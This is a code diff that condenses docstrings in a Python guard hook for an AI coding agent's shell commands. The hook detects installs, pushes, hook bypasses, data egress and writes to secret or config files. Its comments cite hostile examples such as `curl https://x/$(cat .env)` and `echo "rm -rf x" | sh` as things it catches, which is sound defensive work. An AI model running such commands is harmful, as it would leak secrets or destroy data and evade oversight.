@@ -1089,15 +994,7 @@ def shell_fed(line):
 
 
 def scan(line):
-    """Word scanner: yields the REASONS key of each hit (install, push, noverify, destroy, tests, infra), or a
-    (key, rule name) pair for the classes(), drops_data() and runs_download() hits, in order; the caller takes the
-    first one the user has not quieted (loud()), so a quieted hit does not hide a later one.
-
-    A package manager, `git` (for push) and a hook-bypass word count in command position, so a mention (`grep -rn "npm
-    install" docs`, `make SKIP=lint`) passes; `--no-verify`, `HUSKY=0`, `LEFTHOOK=0` and `SKIP=` count anywhere in a
-    line that runs git or a hook runner (HOOK_RUNNERS). In a line that may run text as code (feeds()) every word
-    counts for an install, a push and a hook bypass, as before: `echo "pnpm add zod" | sh` asks. In a line that pipes
-    or here-strings text into a shell (shell_fed()) every word counts for every category: `echo "rm -rf x" | sh`."""
+    """Yields each hit's REASONS key or (key, rule) in order, so a quieted hit does not hide a later one (loud())."""
     segs = []
     fed = shell_fed(line)
     for seg in re.split(r"[;&|()`]", line):
@@ -1147,12 +1044,10 @@ def scan(line):
             if sub and (not x.startswith("-") or x == "--latest"):
                 sub = False
                 yield "install"
-            # A word right after `run`, `exec` or `dlx` names a script or binary (`npm run up`), unless that
-            # word follows a flag and may be its value (`yarn --cwd exec add zod`).
+            # After `run`/`exec`/`dlx` a word is a script (`npm run up`), unless that is a flag's value (`--cwd exec`).
             if pm and x in INSTALL and i not in ran and not (
                     i > 1 and words[i - 1] in ("run", "exec", "dlx") and not words[i - 2].startswith("-")):
-                # A bare update counts only as the manager's first operand (`npm run migrate up` runs a script), and
-                # `bun upgrade` updates bun itself.
+                # A bare update counts only as the first operand (`npm run migrate up`); `bun upgrade` updates bun.
                 sub, upd = True, x in PM_UPDATE and not pmops and not (pm == "bun" and x == "upgrade")
             if pm and not x.startswith("-"):
                 pmops += 1
@@ -1191,8 +1086,7 @@ def scan(line):
 
 
 def agent(raw):
-    """The name of this plugin's agent the call runs in (`agent_type` is `developer-os:<name>`), None in the main
-    session (no agent_type) or another plugin's agent."""
+    """This plugin's agent the call runs in; None in the main session (no agent_type) or another plugin's agent."""
     m = re.search(r'"agent_type"\s*:\s*"developer-os:([^"]*)"', raw)
     return m.group(1) if m else None
 
@@ -1210,11 +1104,7 @@ INSTRUCTIONS = {"claude.md", "agents.md"}
 
 
 def out_of_scope(name, cwd, path):
-    """True when a WRITERS agent edits a path outside its role: docs-writer anything but DOC_PATH, or CLAUDE.md or
-    AGENTS.md; qa-expert anything but TEST_PATH or QA_PATH; implementer CLAUDE.md or AGENTS.md (its worktree is
-    other_worktree()'s to guard). The path is matched relative to the project root
-    (toplevel(cwd)), so a parent directory named `docs` or `tests` above the project does not count; a path in a
-    temp directory passes."""
+    """A WRITERS agent edits outside its role; relative to the project root, so a parent named `docs` does not count."""
     if name not in WRITERS:
         return False
     where = target(cwd if isinstance(cwd, str) and os.path.isabs(cwd) else os.getcwd(), path)
@@ -1281,20 +1171,14 @@ def git_writes(sub, rest):
 
 
 def unquoted(cmd):
-    """The command, JSON-unescaped, with each single-quoted string replaced by `q`, `<` and `>` blanked in
-    each double-quoted one unless it follows `-c` or `eval`, and then quotes, `$` and braces dropped.
-    Backslashes are tracked as the shell does. None when the quotes do not balance, when a double-quoted
-    string holds `$(...)` or a backtick (its own quotes nest), or when text may be fed to a shell (`<<<`,
-    `| sh`): the caller then checks every view."""
+    """The command with quoted text unable to redirect; None when quoting is unclear, so the caller checks every view."""
     try:
         s = json.loads('"%s"' % cmd)
     except ValueError:
         return None
     if re.search(r"<<<|\|\s*(\S*/)?(ba|z|da|k)?sh(\s|$)", s):
         return None
-    # `before` would be every character so far, rebuilt per quote (quadratic); keep a 64-character tail for
-    # the `eval`/`-c` test and a flag for a shell word, fed from the text added since the last quote.
-    # ponytail: a word longer than 64 characters (a long `-c` cluster or path) is cut; lengthen if it matters.
+    # ponytail: a 64-character tail, not all text so far (quadratic); a longer word is cut, lengthen if it matters.
     out, i, tail, frag, shell, last = [], 0, "", "", False, 0
     while i < len(s):
         c = s[i]
@@ -1338,9 +1222,7 @@ HEREDOC = re.compile(r"""(\s(?:-[a-zA-Z]*m|--message)(?:=|\s+))"\$\(\s*cat\s+<<(
 
 
 def in_commit(s, at):
-    """The command that holds position `at` is `git commit`: from the last command break before `at`, past leading
-    `NAME=value` words, a `git` word, its global options, then `commit`. A quoted `;` before `at` cuts the command
-    short and reads as no commit, so the value stays scanned."""
+    """The command that holds `at` is `git commit`; a quoted `;` before `at` reads as no commit, so the value is scanned."""
     words = re.split(r"[;&|()\n]", s[:at])[-1].split()
     k = 0
     while k < len(words) and re.fullmatch(r"[A-Za-z_]\w*=.*", words[k]):
@@ -1354,10 +1236,7 @@ def in_commit(s, at):
 
 
 def heredocs(s):
-    """`git commit -m "$(cat <<'EOF' ... EOF\\n)"` becomes `-m x`: a quoted-delimiter heredoc is never expanded. The
-    body ends at the first line that is the delimiter (`<<-` strips leading tabs), and only `)"` may follow it;
-    anything else after that line is a command the shell runs, so the value stays. Only the `-m` of `git commit`
-    (in_commit()): the same option of another command (`python3 -m`) is scanned."""
+    """`git commit -m "$(cat <<'EOF' ... EOF\\n)"` becomes `-m x` when only `)"` follows the delimiter line."""
     pos = 0
     while True:
         m = HEREDOC.search(s, pos)
@@ -1380,12 +1259,10 @@ def heredocs(s):
 
 
 def runs(quoted):
-    """A quoted value the shell expands into commands: double quotes holding `$(` or a backtick."""
     return quoted[0] == '"' and ("$(" in quoted or "`" in quoted)
 
 
-# A shell word: unquoted characters and quoted strings, after spaces, tabs or a backslash-newline; a bare newline or
-# an operator ends the command.
+# A shell word after spaces, tabs or a backslash-newline; a bare newline or an operator ends the command.
 WORD = re.compile(r"""(?:[ \t]|\\\n)+((?:[^\s;&|()<>"'`\\]+|\\[^\n]|"(?:[^"\\]|\\.)*"|'[^']*')+)""")
 QUOTED = re.compile(r""""(?:[^"\\]|\\.)*"|'[^']*'""")
 # (command, its subcommands whose option values are text, those options).
@@ -1396,9 +1273,7 @@ TEXT_GLOBAL = {"-C", "-c", "--git-dir", "--work-tree", "--namespace", "-R", "--r
 
 
 def texts(s):
-    """Each quoted value of a text option becomes `x`: `-m`, `-F`, `--message`, `--file` or `--grep` of `git commit`,
-    `tag`, `stash`, `merge`, `log` or `notes`, and `--title`, `--body` or `--notes` (`-t`, `-b`, `-n`) of `gh pr`,
-    `issue` or `release`; also as `--body="..."`. A double-quoted value that runs commands stays (runs())."""
+    """Each quoted TEXT_OPTIONS value becomes `x`, unless the shell runs part of it (runs())."""
     cuts, last = [], 0
     for m in re.finditer(r"(?:^|(?<=[\s;&|(]))(?:[^\s;&|()<>\"'`]*/)?(git|gh)(?=\s)", s):
         if m.start() < last:
@@ -1430,20 +1305,14 @@ def texts(s):
     return s
 
 
-# Commands that never run the text they read or are given: a quoted-delimiter heredoc into them is data. `gh` counts
-# only without `api` in its command.
+# Commands that never run the text they read: a quoted-delimiter heredoc into them is data (`gh` only without `api`).
 INERT = {"cat", "tee", "git", "gh", "echo", "printf", "cd", "mkdir", "ls", "pwd", "true", "wc", "head", "tail", "grep",
          "rg", "sort", "diff"}
 HEREDOC_OP = re.compile(r"<<(-?)[ \t]*(?:'(\w+)'|\"(\w+)\"|\\?(\w+))")
 
 
 def bodies(s):
-    """The body of each quoted-delimiter heredoc (`<<'EOF'`, `<<"EOF"`, `<<-'EOF'`) removed, when every heredoc in
-    the command has a quoted delimiter and every command in it (outside the bodies) is INERT: the shell never
-    expands such a body and these commands do not run it, so `gh pr create --body "$(cat <<'EOF' ...)"` and `cat >
-    notes.md <<'EOF'` are not scanned as commands, while `bash <<'EOF'`, `psql <<'EOF'` and `cat <<'EOF' | sh` are.
-    The quotes, `$(...)` nesting and comments are tracked; a backtick, `$'...'`, an unbalanced `)` or an
-    unterminated body leaves the command unchanged."""
+    """Quoted-delimiter heredoc bodies removed when every command is INERT; anything unclear leaves the command as is."""
     if "<<" not in s:
         return s
     cuts, pending, stack, i, n = [], [], [], 0, len(s)
@@ -1528,8 +1397,7 @@ GIT_INERT = {"commit", "tag", "notes", "stash", "merge", "log", "show", "diff", 
 
 
 def builtin(name, rest):
-    """For `git` and `gh`, a built-in subcommand that does not run text (GIT_INERT; `gh pr`, `issue`, `release`), past
-    global options; `git -c` or `--config-env` can define an alias, so it counts as no built-in. True for the rest."""
+    """For `git`/`gh`, a subcommand that runs no text; `git -c` or `--config-env` can define an alias, so it is none."""
     if name not in ("git", "gh"):
         return True
     j = 0
@@ -1542,11 +1410,7 @@ def builtin(name, rest):
 
 
 def messages(cmd):
-    """The command with the text the shell never runs taken out, so its words are not scanned as commands: the text
-    options of git and gh commands (texts(): `git commit -m "..."` among them), `git commit -m "$(cat <<'EOF' ...
-    )"` (heredocs()), and the bodies of quoted-delimiter heredocs into INERT commands (bodies()). Each is scoped to
-    its own command, so `-m "pip"` of `python3` stays. A double-quoted value holding `$(` or a backtick stays, since
-    the shell runs that. The command stays JSON-escaped."""
+    """The command without the text the shell never runs, each scoped to its own command; still JSON-escaped."""
     try:
         s = json.loads('"%s"' % cmd)
     except ValueError:
@@ -1557,9 +1421,7 @@ def messages(cmd):
 
 
 def joined(cmd):
-    """The command with each newline inside single or double quotes turned into a space, the others kept, so a
-    view that reads a newline as `;` keeps `git -c x.y="a\\nb" push -f` one command; backslashes are tracked as the
-    shell does. The command stays JSON-escaped; unchanged when it holds no quoted newline or does not parse."""
+    """A quoted newline becomes a space, so `git -c x.y="a\\nb" push -f` stays one command; still JSON-escaped."""
     try:
         s = json.loads('"%s"' % cmd)
     except ValueError:
@@ -1583,14 +1445,12 @@ def joined(cmd):
 
 
 def scratch(path):
-    """/dev/null, a standard stream, or a path inside a temp directory, after normalizing."""
     t = os.path.normpath(path)
     return t in ("/dev/null", "/dev/stdout", "/dev/stderr") or t.startswith("/dev/fd/") or (t + "/").startswith(TEMP)
 
 
 def redirects(line):
-    """A redirect (`>`, `>>`, `>|`, `&>`, `>&file`) into a file that is not scratch. `=>` and `->` are not
-    redirects."""
+    """A redirect into a file that is not scratch; `=>` and `->` are none."""
     for m in re.finditer(r"(?<![<=-])>[>|]?\s*(&?)([^\s;&|()<>]*)", line):
         target = m.group(2)
         if not target or (m.group(1) and (target.isdigit() or target == "-")):
@@ -1601,10 +1461,7 @@ def redirects(line):
 
 
 def writes(line):
-    """A write-shaped command in any segment: a file-changing binary that writes outside scratch or
-    `sed -i`/`perl -i` in command position, a git subcommand that changes state, `gh pr checkout`, or a
-    formatter or test run that rewrites files (FIX_FLAGS; `-u`/`--update` next to a test runner); the
-    commands in command position or run by a runner (exec_positions)."""
+    """A command in any segment that writes outside scratch or changes git state."""
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
         pos = exec_positions(words)
@@ -1636,9 +1493,7 @@ def writes(line):
 
 
 def rewrites(words, pos, allowed=frozenset()):
-    """In one segment: a formatter or test run that rewrites files (FIX_FLAGS; `-u`/`--update` next to a test
-    runner), `gh pr checkout`, or a git subcommand that changes state (git_writes), at a command position in pos.
-    A git subcommand in allowed passes, except one that stages the whole tree (whole_tree())."""
+    """A rewriting tool run, `gh pr checkout` or a git write in one segment; allowed passes unless whole_tree()."""
     if any(w.split("=")[0] in FIX_FLAGS for w in words) or (
             {"-u", "--update"} & set(words) and TEST_RUNNERS & {w.rsplit("/", 1)[-1] for w in words}):
         return True
@@ -1656,8 +1511,7 @@ def whole_tree(sub, rest):
 
 
 def writer_git(line, name=None):
-    """rewrites() in any segment: what the WRITERS agent name asks for, past its WRITER_GIT. Its own redirects and
-    file writes pass."""
+    """rewrites() in any segment, past the agent's WRITER_GIT; its own redirects and file writes pass."""
     allowed = WRITER_GIT.get(name, frozenset())
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
@@ -1686,8 +1540,7 @@ WGET_VALUE = set("OoaPietTwQUBlARDXI")
 
 
 def curl_sends(rest):
-    """(REASONS key, rule) for a curl with these words: a body, form, upload, config or file header ("egress"), a
-    method other than GET or HEAD ("egress"), or an output file outside scratch or `-O` ("readonly"); else None."""
+    """(REASONS key, rule) for a curl that sends ("egress") or writes outside scratch ("readonly"); else None."""
     out = lambda v: v != "-" and not scratch(v)
     k = 0
     while k < len(rest) and rest[k] != "--":
@@ -1720,9 +1573,7 @@ def curl_sends(rest):
 
 
 def wget_sends(rest):
-    """(REASONS key, rule) for a wget with these words: a body, method, URL list or wgetrc command ("egress"), or a
-    download or log into the tree ("readonly"): each `-O`/`-P` and `-o`/`-a` into scratch (`-O -` is stdout), and
-    without `-O` or `-P` only `--spider`, which saves nothing."""
+    """(REASONS key, rule) for a wget that sends ("egress") or saves into the tree ("readonly"; `--spider` saves nothing)."""
     docs, logs = [], []
     for k, x in enumerate(rest):
         nxt = rest[k + 1] if k + 1 < len(rest) else ""
@@ -1753,9 +1604,7 @@ def wget_sends(rest):
 
 
 def gh_sends(rest, line):
-    """The rule when `gh` (rest: its words) acts on GitHub, None for a read: a subcommand other than GH_READS (or
-    GH_TOP_READS, `auth status`, `--help`), a `gh api` request other than GET or with `--input`, or `gh api graphql`
-    whose line holds `mutation` or reads a field from a file (`-F query=@q.graphql`)."""
+    """The rule when `gh` acts on GitHub, None for a read; a graphql query read from a file (`-F query=@q`) counts."""
     # Help only as a flag of its own: after an option (`-t -h`, `-d --help`) it is that option's value.
     if any(x in ("--help", "-h") and (k == 0 or not rest[k - 1].startswith("-")) for k, x in enumerate(rest)):
         return None
@@ -1774,9 +1623,7 @@ def gh_sends(rest, line):
 
 
 def egress(line):
-    """(REASONS key, rule) when a command in command position, or run by a runner, sends data off this machine or
-    acts on GitHub: gh_sends(), curl_sends(), wget_sends(), a NET_SEND command, `git send-email`, or a curl or wget
-    URL that leaks() (a secret, a long query, a base64 or hex run); None otherwise. For the READ_ONLY agents."""
+    """(REASONS key, rule) when a command sends data off this machine or acts on GitHub; for the READ_ONLY agents."""
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
         pos = exec_positions(words)
@@ -1800,7 +1647,6 @@ def egress(line):
 
 
 def fetches(line):
-    """curl or wget in command position, or run by a runner, in any segment of a view."""
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
         if any(words[i].rsplit("/", 1)[-1] in FETCHERS for i in exec_positions(words)):
@@ -1809,9 +1655,7 @@ def fetches(line):
 
 
 def fetch_expands(cmd):
-    """A curl or wget word in the command, JSON-unescaped, followed before the next command break by a shell
-    expansion (EXPANDS): the URL or a header is built when the command runs (`curl https://x/$(cat .env)`), so
-    leaks(), which reads the words as written, cannot see what it sends. Quotes are not tracked: `'$x'` counts too."""
+    """curl or wget with a shell expansion (`curl https://x/$(cat .env)`), whose sent text leaks() cannot see."""
     try:
         s = json.loads('"%s"' % cmd)
     except ValueError:
@@ -1823,9 +1667,7 @@ def fetch_expands(cmd):
 
 
 def sent(views, u, cmd=""):
-    """The first egress() hit in the views or in u, unquoted()'s reading (None when its quotes do not balance), where
-    a single-quoted `--jq '.a | .b'` is one word, so a field after it stays in the `gh api` segment; else a curl or
-    wget in command position whose words the shell expands (fetch_expands() on cmd, before the views drop `$`)."""
+    """The first egress() hit; u keeps `--jq '.a | .b'` one word, so a field after it stays in the `gh api` segment."""
     hit = next((h for h in map(egress, views + ([u] if u is not None else [])) if h), None)
     if not hit and fetch_expands(cmd) and any(fetches(v) for v in views):
         hit = "egress", "url-expand"
@@ -1833,7 +1675,6 @@ def sent(views, u, cmd=""):
 
 
 def commits(line):
-    """`git commit` in any segment: `commit` is git's subcommand, after its global options."""
     for seg in re.split(r"[;&|()`]", line):
         if any(sub == "commit" for sub, _ in git_subs([w for w in re.split(r"[ \t\n]+", seg) if w])):
             return True
@@ -1861,8 +1702,7 @@ SHELL_RC = (".bashrc", ".bash_profile", ".bash_login", ".bash_aliases", ".bash_l
 
 
 def hook_config(p):
-    """A normalized path that sets git hooks: HOOK_FILES, anything under HOOK_DIRS, or in a `.git` directory its
-    `config`, `config.worktree` (also a linked worktree's, `.git/worktrees/<name>/config.worktree`) or `hooks/`."""
+    """A path that sets git hooks, a linked worktree's `.git/worktrees/<name>/config.worktree` included."""
     parts = p.split(os.sep)
     if parts[-1] in HOOK_FILES or any(d in HOOK_DIRS for d in parts):
         return True
@@ -1875,12 +1715,7 @@ def hook_config(p):
 
 
 def protected(path):
-    """"protected" for a secret file, the agent's own user-level config, a shell startup file in the home directory,
-    or the project's agent config (`.claude/settings.json`, `.claude/settings.local.json`, `.claude/hooks/`,
-    `.mcp.json` in any directory); "hooks" for a file that sets git hooks (hook_config(), `~/.gitconfig`,
-    `~/.config/git/`); "rules" for a project's guard rules file (RULES_FILE in any directory); None otherwise; by the
-    path as written (`~` expanded, normalized), by each link it passes through, or by the path its links resolve to,
-    compared without case (macOS volumes ignore it). A path Python cannot resolve (a NUL byte) counts as protected."""
+    """"protected", "hooks", "rules" or None, by the path, each link hop and its target, without case (macOS volumes ignore it)."""
     try:
         paths = forms(path) | {h.lower() for h in hops(os.path.abspath(os.path.expanduser(path)))}
         files, dirs, gits = home_config()
@@ -1910,10 +1745,7 @@ HOME_CONFIG = []
 
 
 def home_config():
-    """(files, directory prefixes, git config prefixes) under the home directory and `$CLAUDE_CONFIG_DIR`, lower
-    case; built once per process, so a Bash line with many written paths pays for it once. Each prefix ends in
-    os.sep and is matched against the path with os.sep appended: the directory itself and anything below it count,
-    `~/.sshx` does not."""
+    """(files, dir prefixes, git config prefixes), built once; each prefix ends in os.sep, so `~/.sshx` is not `~/.ssh`."""
     if HOME_CONFIG:
         return HOME_CONFIG[0]
     homes = forms("~")
@@ -1934,8 +1766,7 @@ def home_config():
 
 
 def toplevel(cwd):
-    """The nearest directory at or above cwd that holds `.git`, symlinks resolved; None when there is none or cwd
-    is no absolute path of a directory."""
+    """The nearest directory at or above an absolute cwd that holds `.git`, symlinks resolved, or None."""
     if not isinstance(cwd, str) or not os.path.isabs(cwd) or not os.path.isdir(cwd):
         return None
     d = os.path.realpath(cwd)
@@ -1955,13 +1786,7 @@ def target(cwd, path):
 
 
 def other_worktree(cwd, path, plans=True):
-    """When cwd is inside a linked worktree (its `.git` is a file) and path lies in another worktree of the same
-    repository, the scope for the ask log: "sibling" for a sibling worktree, "ignored" or "tracked" for the main
-    checkout; False otherwise. Worktrees nest (`.claude/worktrees/x` inside the main checkout), so the deepest listed
-    worktree that holds the path decides. The main checkout is never checked: an orchestrator writes into its lanes'
-    worktrees. With plans, a git-ignored file in the main checkout's planning location passes (plan_file()): plans
-    and backlogs are git-ignored, so they exist only there. One bounded `git worktree list`; a failure of it is no
-    check, a failure of `git check-ignore` reads as tracked."""
+    """From a linked worktree, the ask-log scope of a path in another one; worktrees nest, so the deepest decides."""
     top, trees = linked(cwd)
     if not top:
         return False
@@ -1993,8 +1818,7 @@ GIT_DEADLINE = []
 
 
 def git_timeout():
-    """The timeout for the next git call: at most 3 s, and what is left of GIT_SECONDS since the first git call of
-    this process. Raises OSError when nothing is left, so a hung repository cannot use up the hook's timeout."""
+    """At most 3 s and what is left of GIT_SECONDS; OSError when none is, so a hung repository cannot use up the timeout."""
     now = time.monotonic()
     if not GIT_DEADLINE:
         GIT_DEADLINE.append(now + GIT_SECONDS)
@@ -2005,9 +1829,7 @@ def git_timeout():
 
 
 def git_ignored(root, rel):
-    """`git check-ignore` reports rel as ignored in the checkout at root (its own rules, info/exclude, the global
-    excludes file); a tracked file is never ignored. Raises when git fails, takes over 3 s or the rest of the git
-    time budget (git_timeout()), or has run IGNORE_MAX times in this process (a Bash line may name many paths)."""
+    """Raises when git fails, runs out of time or has run IGNORE_MAX times (a Bash line may name many paths)."""
     if IGNORE_RUNS[0] >= IGNORE_MAX:
         raise OSError("too many git check-ignore runs")
     IGNORE_RUNS[0] += 1
@@ -2020,8 +1842,7 @@ def git_ignored(root, rel):
 
 
 def plan_file(root, rel):
-    """rel (relative to the checkout at root) is in the planning location: a file under `docs/plans/`, `TODO.md` or
-    `TODO-done.md`, or a path a `Backlog:` line of the checkout's AGENTS.md or CLAUDE.md names; compared without case."""
+    """rel is under `docs/plans/`, `TODO.md`, `TODO-done.md` or a `Backlog:` path; compared without case."""
     r = rel.replace(os.sep, "/").lower()
     if r.startswith("docs/plans/") or r in ("todo.md", "todo-done.md"):
         return True
@@ -2046,9 +1867,7 @@ LINKED = {}
 
 
 def linked(cwd):
-    """(this worktree's top level, every listed worktree), both lower case, when cwd is inside a linked worktree;
-    (None, []) otherwise. One bounded `git worktree list` per cwd and process, so a Bash line that names many paths
-    pays for it once."""
+    """(this worktree's top level, every listed worktree), lower case, inside a linked worktree; cached per cwd."""
     if cwd in LINKED:
         return LINKED[cwd]
     LINKED[cwd] = (None, [])  # a git failure below leaves this answer: no check
@@ -2077,11 +1896,7 @@ RULE_GLOB = re.compile(r"[A-Za-z0-9._/@+*?-]{1,128}")
 
 
 def project_rules(cwd):
-    """(project root, command rules, path rules) from RULES_FILE at the root (toplevel(cwd), or cwd outside
-    git). The file can only add questions: it must be a regular file of at most RULES_BYTES holding exactly
-    `{"ask": [...]}` with at most RULES_MAX entries, each `{"command": [words]}` (1 to 8 literal words) or
-    `{"path": "glob"}` (relative, no `..`, at most 8 `*`). Anything else, an `allow` key or a regex included, makes
-    the whole file void: no rule is read from it."""
+    """(project root, command rules, path rules) from RULES_FILE; anything malformed voids the whole file."""
     none = (None, [], [])
     try:
         root = toplevel(cwd) or (os.path.realpath(cwd) if isinstance(cwd, str) and os.path.isabs(cwd) and os.path.isdir(cwd) else None)
@@ -2112,9 +1927,7 @@ def project_rules(cwd):
 
 
 def glob_match(pat, s):
-    """Whole-string match of a path glob: `*` and `?` stay inside one path segment, `**` crosses `/`, and `**/`
-    at the start of a segment also matches no directory (`**/a` is `a` and `x/y/a`). The positions in the
-    pattern are advanced together, one step per character, so no pattern backtracks."""
+    """Whole-string path glob match; all pattern positions advance together, so no pattern backtracks."""
     toks = re.findall(r"\*\*|[^*]|\*", pat)
 
     def close(states):
@@ -2149,9 +1962,7 @@ def glob_match(pat, s):
 
 
 def project_path(cwd, path):
-    """True when file_path, relative to the project root, matches a path rule of the project; compared without
-    case, so `infra/PROD/x.tf` on a macOS volume matches `infra/prod/**` (on a case-sensitive one it asks once
-    more than needed)."""
+    """file_path matches a project path rule, without case as on a macOS volume."""
     root, _, globs = project_rules(cwd)
     if not globs:
         return False
@@ -2166,8 +1977,7 @@ def project_path(cwd, path):
 
 
 def project_command(cwd, views):
-    """True when a command rule of the project is a word prefix of a command in command position (the first
-    word also by its base name, so `/usr/bin/make deploy` matches `["make", "deploy"]`)."""
+    """A project command rule is a word prefix of a command; `/usr/bin/make deploy` matches `["make", "deploy"]`."""
     _, commands, _ = project_rules(cwd)
     if not commands:
         return False
@@ -2183,8 +1993,7 @@ def project_command(cwd, views):
 
 
 def names_rules(word):
-    """A word that can stand for the project's rules file, compared without case: the file itself, the `.claude`
-    directory that holds it, or a glob inside `.claude/` that may expand to it (`rm .claude/*`)."""
+    """A word that may name the rules file: the file, its `.claude` directory or a glob there (`rm .claude/*`)."""
     w = word.lower().rstrip("/")
     return (w.endswith(RULES_FILE.rsplit("/", 1)[1]) or w == ".claude" or w.endswith("/.claude")
             or (".claude/" in w and re.search(r"[*?\[]", w) is not None))
@@ -2201,12 +2010,7 @@ def redirect_targets(line):
 
 
 def operand_targets(line):
-    """(word, command) for each operand a command in command position (exec_positions) writes, moves or removes: a
-    WRITE_BIN command but `mkdir` (for `cp`, `install`, `ln` the last operand, for `dd` its `of=`, for `chmod`,
-    `chown`, `chgrp` the operands after the mode or owner, a symbolic `-x` mode included; for `mv` the source too:
-    moving a file away drops it), `sed`/`perl -i`, and a git write (GIT_WRITE) other than staging (`git add`, `git
-    restore --staged` change no file), whose command is `git` for one that rewrites the paths it names (GIT_PATHS) and
-    `git-other` for the rest (a pathspec commit, `git commit -- a.yml`, writes no file)."""
+    """(word, command) per operand written, moved or removed; `mv`'s source too, and `git-other` for a pathspec commit."""
     out = []
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
@@ -2235,21 +2039,18 @@ def operand_targets(line):
 
 
 def rules_file_written(line):
-    """A command that writes, moves or removes the project's rules file: one of its operand_targets() (not a mode
-    change) or a redirect into it. Reading it, or a write of another file in the same command, passes."""
+    """A command that writes, moves or removes the project's rules file; reading it or a mode change passes."""
     return any(names_rules(w) for w in redirect_targets(line)) or any(
         names_rules(w) for w, name in operand_targets(line) if name not in MODES)
 
 
 def bash_path(word):
-    """A view's word as a path: a view drops `$`, so `$HOME/x` reads `HOME/x`, which stands for `~/x`.
-    ponytail: a relative directory literally named HOME counts as the home directory."""
+    """A view reads `$HOME/x` as `HOME/x`, i.e. `~/x`. ponytail: a relative directory named HOME counts as home."""
     return "~/" + word[5:] if word.startswith("HOME/") else word
 
 
 def protected_written(targets, reds):
-    """protected() of the first written path that holds secrets, agent or shell config, or git hook config (a mode
-    change counts only for hook config: `chmod -x .husky/pre-commit`); rules are rules_file_written()'s."""
+    """protected() of the first written path; a mode change counts only for hook config (`chmod -x .husky/pre-commit`)."""
     for word, name in [(w, ">") for w in reds] + [t for t in targets if t[1] != "git-other"]:
         kind = protected(bash_path(word)) if word not in ("", "-") else None
         if kind and kind != "rules" and (name not in MODES or kind == "hooks"):
@@ -2261,8 +2062,7 @@ PM_DIR = {"-C", "--dir", "--prefix", "--cwd"}
 
 
 def dirs_entered(line):
-    """Directories a command works in: `cd X`, a git write under `git -C X`, and the `-C`, `--dir`, `--prefix` or
-    `--cwd` value of npm, pnpm, yarn or bun (any subcommand: a script it runs writes there)."""
+    """`cd X`, a git write under `git -C X`, and a package manager's PM_DIR value (a script it runs writes there)."""
     out = []
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
@@ -2288,9 +2088,7 @@ def dirs_entered(line):
 
 
 def worktree_written(cwd, targets, reds, views):
-    """From a linked worktree, a Bash write into another worktree of the repository (other_worktree()): a written
-    operand, a redirect, or a directory the command works in (dirs_entered()). A temp path counts too: a worktree
-    may live in one."""
+    """From a linked worktree, a Bash write into another one; a temp path counts too, since a worktree may live there."""
     if not linked(cwd)[0]:
         return False
     keep = lambda w: w and not w.isdigit() and w != "-"
@@ -2302,8 +2100,7 @@ def worktree_written(cwd, targets, reds, views):
 
 
 def stashes(cwd, views):
-    """From a linked worktree, a `git stash` that adds or takes an entry (bare, `push`, `save`, `pop`, `apply`,
-    `branch`, or options only): every worktree shares the stash. `list`, `show`, `create`, `store` pass."""
+    """From a linked worktree, a `git stash` that adds or takes an entry: every worktree shares the stash."""
     if not any("stash" in v for v in views) or not linked(cwd)[0]:
         return False
     for v in views:
@@ -2316,9 +2113,7 @@ def stashes(cwd, views):
 
 
 def delegate(raw, cwd):
-    """A delegate: a subagent (the hook input has `agent_id`) or a parallel-lanes lane: cwd in
-    `<root>/.worktrees/<run>/<lane>`, or the older `<root>/.worktrees/<lane>`. The run's integration worktree
-    (`<root>/.worktrees/<run>/_integrate`) is the orchestrator's own, where it merges the lanes, so it is none."""
+    """A subagent or a parallel-lanes lane; the run's `_integrate` worktree is the orchestrator's own, so it is none."""
     if re.search(r'"agent_id"\s*:\s*"[^"]', raw):
         return True
     top = toplevel(cwd)
@@ -2346,18 +2141,15 @@ def delegate_git(line):
 
 
 def hook_cwd(raw):
-    """`cwd` of the hook input: the session's working directory when the hook runs."""
     return json.loads(raw).get("cwd")
 
 
-# npx options after which it fetches nothing (`--no`), or runs a shell line instead of a package (`-c`); `-y` is the
-# install check's.
+# npx options after which it fetches nothing (`--no`) or runs a shell line (`-c`); `-y` is the install check's.
 NPX_OFF = {"--no", "--no-install", "-y", "--yes", "-c", "--call"}
 
 
 def npx_packages(rest):
-    """The packages an npx call names: each `-p`/`--package` value, else the first operand; none after an NPX_OFF
-    option, and a path (`./bin/x`) is no package."""
+    """Each `-p`/`--package` value, else the first operand; none after NPX_OFF, and a path (`./bin/x`) is no package."""
     pkgs, j = [], 0
     while j < len(rest) and rest[j].startswith("-"):
         o = rest[j]
@@ -2377,9 +2169,7 @@ def npx_packages(rest):
 
 
 def npx_local(bases, spec):
-    """True when the package of an npx spec (`tsc`, `@scope/tool@1.2`) is installed in a `node_modules` at or above
-    one of the bases, or its bin is on PATH, so npx runs it without a download. A git or URL spec (`github:o/r`) is
-    never local; a spec of another shape counts as local (fail open)."""
+    """npx runs the spec without a download; a git or URL spec never is, an odd-shaped one counts (fail open)."""
     if ":" in spec:
         return False
     name = "@" + spec[1:].split("@", 1)[0] if spec.startswith("@") else spec.split("@", 1)[0]
@@ -2402,10 +2192,7 @@ def npx_local(bases, spec):
 
 
 def npx_fetches(cwd, views):
-    """`npx <package>` in command position (also after a runner such as `pnpm exec`) whose package is not local
-    (npx_local()): npx then downloads it, and with no terminal it runs it without the prompt it shows a user. Without
-    an absolute cwd that is a directory, nothing is checked (fail open). A `cd <dir>` earlier in the line adds that
-    directory to the lookup (`cd web && npx tsc`)."""
+    """`npx <package>` not installed locally: with no terminal npx downloads and runs it without its usual prompt."""
     if not (isinstance(cwd, str) and os.path.isabs(cwd) and os.path.isdir(cwd)):
         return False
     for v in views:
@@ -2441,8 +2228,7 @@ RAW = []
 
 
 def ask_ids():
-    """{"session": ...}: the 16-hex-digit sha256 prefix of the input's session_id, only when the input has it, so
-    the ask log can count asks per session without holding the id."""
+    """A session_id hash, so the ask log can count asks per session without holding the id."""
     import hashlib  # here, not at the top: only an ask pays for it
     data = json.loads(RAW[-1]) if RAW else None
     v = data.get("session_id") if isinstance(data, dict) else None
